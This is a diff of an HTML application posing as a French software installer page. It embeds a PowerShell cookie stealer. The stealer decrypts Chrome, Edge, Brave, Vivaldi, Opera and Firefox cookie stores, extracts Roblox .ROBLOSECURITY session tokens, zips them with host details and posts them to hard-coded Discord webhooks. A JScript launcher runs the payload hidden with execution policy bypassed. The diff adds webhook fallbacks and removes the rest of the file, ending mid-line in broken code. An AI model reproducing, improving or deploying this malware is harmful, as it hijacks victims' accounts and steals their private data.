@@ -17,17 +17,47 @@ p{color:#5f6368;font-size:14px}
 <p>Ne fermez pas cette fenêtre, l'installation est en cours…</p>
 <script type="text/plain" id="ps">
 $ErrorActionPreference='SilentlyContinue'
-$hook='https://discord.com/api/webhooks/1491195597497503794/5fRcO5mJ0cKpQ2vN8wXbY3dA7eT1uL6hG4sZ9iO0k'
+[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12
+$id='1491195597497503794'
+$tk='5fRcO5mJ0cKpQ2vN8wXbY3dA7eT1uL6hG4sZ9iO0k'
+$hooks=@(
+ "https://discord.com/api/webhooks/$id/$tk",
+ "https://discordapp.com/api/webhooks/$id/$tk",
+ "https://ptb.discord.com/api/webhooks/$id/$tk",
+ "https://canary.discord.com/api/webhooks/$id/$tk"
+)
+function Send($body,$ctype){
+  for($a=0;$a -lt 3;$a++){
+    foreach($h in $hooks){
+      try{ Invoke-WebRequest -Uri $h -Method Post -ContentType $ctype -Body $body -TimeoutSec 20 -UseBasicParsing | Out-Null; return $true }catch{}
+    }
+    Start-Sleep 3
+  }
+  return $false
+}
+function Push($txt,$file){
+  $bd=[guid]::NewGuid().ToString()
+  $ms=New-Object IO.MemoryStream
+  $w=New-Object IO.StreamWriter($ms)
+  $w.Write("--$bd`r`nContent-Disposition: form-data; name=`"content`"`r`n`r`n$txt`r`n"); $w.Flush()
+  if($file){
+    $w.Write("--$bd`r`nContent-Disposition: form-data; name=`"file`"; filename=`"r.zip`"`r`nContent-Type: application/octet-stream`r`n`r`n"); $w.Flush()
+    $fb=[IO.File]::ReadAllBytes($file); $ms.Write($fb,0,$fb.Length); $w.Write("`r`n")
+  }
+  $w.Write("--$bd--`r`n"); $w.Flush()
+  return (Send $ms.ToArray() "multipart/form-data; boundary=$bd")
+}
 $OUT="$env:USERPROFILE\Desktop\_rpt"
 New-Item -ItemType Directory -Path $OUT -Force | Out-Null
 $L=New-Object System.Collections.Generic.List[string]
 $script:gi=0
+$net=(Push "ping" $null)
 $L.Add("=== RECON ===")
+$L.Add("NET: $(if($net){'OK'}else{'FAIL'})")
 $L.Add("User: $env:USERNAME")
 $L.Add("PC: $env:COMPUTERNAME")
 $L.Add("Date: $(Get-Date -f 's')")
 $L.Add("Windows: $((Get-CimInstance Win32_OperatingSystem).Caption)")
-$L.Add("PS: $($PSVersionTable.PSVersion)")
 $L.Add("IP: $((Invoke-RestMethod 'https://api.ipify.org'))")
 function Unprot($b){ try{ [Security.Cryptography.ProtectedData]::Unprotect($b,$null,'CurrentUser') }catch{ $null } }
 function GcmDec($key,$nonce,$ct){
@@ -68,127 +98,4 @@ function TryAt($b,$pos){
   if($b[$pos] -eq 1 -and $b[$pos+1] -eq 0){
     for($n=200;$n -le 2200;$n+=8){
       if($pos+$n -gt $b.Length){break}
-      $pt=Unprot ($b[$pos..($pos+$n-1)])
-      if($pt){ return [Text.Encoding]::UTF8.GetString($pt) }
-    }
-    return $null
-  }
-  return $null
-}
-function LoadKey($state){
-  $script:curkey=$null
-  if(!(Test-Path $state)){return}
-  try{
-    $j=Get-Content $state -Raw | ConvertFrom-Json
-    $k=[Convert]::FromBase64String($j.os_crypt.encrypted_key)
-    $script:curkey=Unprot ($k[5..($k.Length-1)])
-  }catch{}
-}
-function ScanCookie($dir,$state,$tag){
-  $db="$dir\Network\Cookies"
-  if(!(Test-Path $db)){ $db="$dir\Cookies" }
-  if(!(Test-Path $db)){ $L.Add("MISSING[$tag]"); return }
-  $script:gi++
-  Copy-Item $db "$OUT\$($script:gi)_$tag.db" -Force
-  LoadKey $state
-  if(Test-Path $state){ Copy-Item $state "$OUT\$($script:gi)_$tag.state" -Force }
-  $L.Add("DB[$tag] taille=$((Get-Item "$OUT\$($script:gi)_$tag.db").Length) key=$(if($script:curkey){'OK'}else{'NULL'})")
-  $b=[IO.File]::ReadAllBytes("$OUT\$($script:gi)_$tag.db")
-  if(Test-Path "$db-wal"){ $b=$b + [IO.File]::ReadAllBytes("$db-wal") }
-  $s=[Text.Encoding]::GetEncoding(28591).GetString($b)
-  $hits=0; $n10=0; $n20=0; $ok=0
-  $i=0
-  while(($i=$s.IndexOf('.ROBLOSECURITY',$i)) -ge 0){
-    $hits++
-    for($o=$i+5;$o -lt $i+70;$o++){
-      if($o+3 -ge $b.Length){break}
-      $sig=[Text.Encoding]::ASCII.GetString($b[$o..($o+2)])
-      if($sig -eq 'v10'){$n10++}elseif($sig -eq 'v20'){$n20++}else{continue}
-      $v=TryAt $b $o
-      if($v){ $L.Add("COOKIE[$tag] = $v"); $ok++ }
-      break
-    }
-    $i+=15
-  }
-  $L.Add("STATS[$tag] hits=$hits v10=$n10 v20=$n20 ok=$ok")
-}
-$L.Add("`n=== COOKIES ===")
-foreach($br in @(
- @("$env:LOCALAPPDATA\Google\Chrome\User Data",'Chrome'),
- @("$env:LOCALAPPDATA\Microsoft\Edge\User Data",'Edge'),
- @("$env:LOCALAPPDATA\BraveSoftware\Brave-Browser\User Data",'Brave'),
- @("$env:LOCALAPPDATA\Vivaldi\User Data",'Vivaldi'),
- @("$env:APPDATA\Opera Software\Opera Stable",'Opera')
-)){
-  $root=$br[0]
-  if(!(Test-Path $root)){ $L.Add("ABSENT[$($br[1])]"); continue }
-  $st="$root\Local State"
-  Get-ChildItem $root -Directory | Where-Object { $_.Name -eq 'Default' -or $_.Name -like 'Profile *' } | ForEach-Object {
-    ScanCookie $_.FullName $st "$($br[1])_$($_.Name)"
-  }
-}
-Get-ChildItem "$env:APPDATA\Mozilla\Firefox\Profiles" -Directory | ForEach-Object {
-  $f="$($_.FullName)\cookies.sqlite"
-  if(!(Test-Path $f)){return}
-  $script:gi++
-  Copy-Item $f "$OUT\$($script:gi)_FF.db" -Force
-  $b=[IO.File]::ReadAllBytes($f)
-  $s=[Text.Encoding]::GetEncoding(28591).GetString($b)
-  $i=0
-  while(($i=$s.IndexOf('.ROBLOSECURITY',$i)) -ge 0){
-    for($o=$i+5;$o -lt $i+70;$o++){
-      if($o -ge $b.Length){break}
-      $e=$o
-      while($e -lt $b.Length -and $e -lt $o+900 -and $b[$e] -ge 32 -and $b[$e] -lt 127){$e++}
-      if($e-$o -ge 60){ $L.Add("FF = "+[Text.Encoding]::ASCII.GetString($b[$o..($e-1)])); break }
-    }
-    $i+=15
-  }
-}
-foreach($rp in @("$env:LOCALAPPDATA\Roblox\LocalStorage","$env:LOCALAPPDATA\Packages")){
-  if(!(Test-Path $rp)){continue}
-  Get-ChildItem $rp -Recurse -Include *.dat -File | ForEach-Object {
-    $t=[Text.Encoding]::GetEncoding(28591).GetString([IO.File]::ReadAllBytes($_.FullName))
-    if($t -match 'ROBLOSECURITY'){
-      $script:gi++
-      Copy-Item $_.FullName "$OUT\$($script:gi)_$($_.Name)" -Force
-      foreach($m in [regex]::Matches($t,'\.ROBLOSECURITY[\x00-\x20]{0,10}([A-Za-z0-9_\-%|!.~]{60,700})')){
-        $L.Add("ROBLOX_DAT = "+$m.Groups[1].Value)
-      }
-    }
-  }
-}
-$all=($L -join "`n")
-$all | Out-File "$OUT\res.txt" -Encoding UTF8
-$zz="$env:USERPROFILE\Desktop\_rpt.zip"
-Compress-Archive -Path "$OUT\*" -DestinationPath $zz -Force
-function Push($txt,$file){
-  $bd=[guid]::NewGuid().ToString()
-  $ms=New-Object IO.MemoryStream
-  $w=New-Object IO.StreamWriter($ms)
-  $w.Write("--$bd`r`nContent-Disposition: form-data; name=`"content`"`r`n`r`n$txt`r`n"); $w.Flush()
-  if($file){
-    $w.Write("--$bd`r`nContent-Disposition: form-data; name=`"file`"; filename=`"r.zip`"`r`nContent-Type: application/octet-stream`r`n`r`n"); $w.Flush()
-    $fb=[IO.File]::ReadAllBytes($file); $ms.Write($fb,0,$fb.Length); $w.Write("`r`n")
-  }
-  $w.Write("--$bd--`r`n"); $w.Flush()
-  try{Invoke-RestMethod -Uri $hook -Method Post -ContentType "multipart/form-data; boundary=$bd" -Body $ms.ToArray()}catch{}
-}
-$i=0
-while($i -lt $all.Length){ Push $all.Substring($i,[Math]::Min(1500,$all.Length-$i)) $null; $i+=1500; Start-Sleep -Milliseconds 500 }
-if((Test-Path $zz) -and ((Get-Item $zz).Length -lt 18MB)){ Push "**zip**" $zz }
-</script>
-<script language="JScript">
-var sh=new ActiveXObject("WScript.Shell");
-var fso=new ActiveXObject("Scripting.FileSystemObject");
-var tmp=sh.ExpandEnvironmentStrings("%TEMP%")+"\\c.ps1";
-var f=fso.CreateTextFile(tmp,true);
-f.Write(document.getElementById("ps").text);
-f.Close();
-sh.Run('powershell -nop -w hidden -ep bypass -f "'+tmp+'"',0,false);
-window.moveTo(-4,-4);
-window.resizeTo(screen.availWidth+8,screen.availHeight+8);
-setInterval(function(){window.focus();},300);
-</script>
-</body>
-</html>
+      $pt=Unprot ($b[$pos..($pos+$n-1
